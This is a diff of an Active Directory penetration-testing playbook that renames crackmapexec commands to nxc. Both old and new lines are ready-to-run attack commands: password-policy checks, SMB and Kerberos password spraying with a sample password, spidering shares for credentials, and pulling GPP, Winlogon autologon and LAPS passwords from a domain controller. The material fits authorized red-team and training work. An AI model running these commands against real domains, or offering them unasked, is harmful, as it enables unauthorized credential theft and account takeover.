@@ -148,8 +148,8 @@ Get-ForestTrust
 
 ```bash
 # ALWAYS check before spraying
-# crackmapexec
-cme smb <dc_ip> -u user -p pass --pass-pol
+# nxc
+nxc smb <dc_ip> -u user -p pass --pass-pol
 
 # enum4linux-ng
 enum4linux-ng -P -u <user> -p <pass> <dc_ip>
@@ -180,8 +180,8 @@ Rule: if LockoutBadCount = 5, spray maximum 3 passwords and wait LockoutDuration
 Test one password across many accounts. Respects lockout — always check policy first.
 
 ```bash
-# crackmapexec spray (SMB)
-crackmapexec smb <dc_ip> -u users.txt -p 'Password2024!' --continue-on-success
+# nxc spray (SMB)
+nxc smb <dc_ip> -u users.txt -p 'Password2024!' --continue-on-success
 
 # kerbrute spray (Kerberos — lower noise than SMB)
 kerbrute passwordspray -d domain.local --dc <dc_ip> users.txt 'Password2024!'
@@ -301,8 +301,8 @@ Select-String -Path snaffler.log -Pattern "(password|credential|secret)" -CaseSe
 ```
 
 ```bash
-# CrackMapExec spider_plus module
-crackmapexec smb <target> -u user -p pass -M spider_plus --share 'Department Shares'
+# nxc spider_plus module
+nxc smb <target> -u user -p pass -M spider_plus --share 'Department Shares'
 
 # SMBMap — enumerate readable shares
 smbmap -u user -p pass -d domain.local -H <dc_ip>
@@ -329,8 +329,8 @@ Get-ItemProperty -Path 'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlo
 Get-ItemProperty -Path 'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon\' -Name "DefaultPassword"
 
 # GPP passwords (legacy — MS14-025, still found in old environments)
-crackmapexec smb <dc_ip> -u user -p pass -M gpp_autologin
-crackmapexec smb <dc_ip> -u user -p pass -M gpp_password
+nxc smb <dc_ip> -u user -p pass -M gpp_autologin
+nxc smb <dc_ip> -u user -p pass -M gpp_password
 ```
 
 ---
@@ -379,7 +379,7 @@ REG QUERY HKEY_LOCAL_MACHINE\Software\Microsoft\Windows\CurrentVersion\Policies\
 LAPS (Local Administrator Password Solution) stores unique local admin passwords in AD. If you have `ReadLAPSPassword` rights (or `GenericAll`/`AllExtendedRights` on computer objects), you can read them.
 
 ```bash
-# Enumerate LAPS with nxc/crackmapexec (from Linux)
+# Enumerate LAPS with nxc (from Linux)
 nxc ldap <dc_ip> -u user -p pass -M laps
 nxc ldap <dc_ip> -u user -p pass -M laps -O computer="TARGET-"
 
